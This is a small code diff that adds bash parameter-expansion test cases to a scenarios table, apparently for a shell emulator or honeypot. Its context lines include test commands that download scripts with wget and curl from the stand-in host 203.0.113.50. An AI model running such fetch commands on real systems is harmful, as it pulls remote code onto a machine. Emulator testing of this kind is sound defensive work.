@@ -87,6 +87,8 @@ SCENARIOS = {
         "touch -d '2020-01-01' old", "touch -a -t 201801010000 old", "stat old", "touch -r nope x",
         "nosuchcmd", "echo $?", "ls /nope", "echo $?", "false || echo \"rc=$?\"",
         "echo $$ $PPID $0 $# [$1]", "ps -ef | grep bash", "wget http://h/$?.sh",
+        "E=", "Y=abc", 'echo "[${NOPE:-d}][${E:-d}][${E-d}][${Y:+alt}][${E+alt}][${#Y}][${#NOPE}]"',
+        "cd ${TMPDIR:-/tmp}; pwd",
     ],
     "downloads": [
         "wget http://203.0.113.50/x.sh", "curl -O http://203.0.113.50/y.sh",
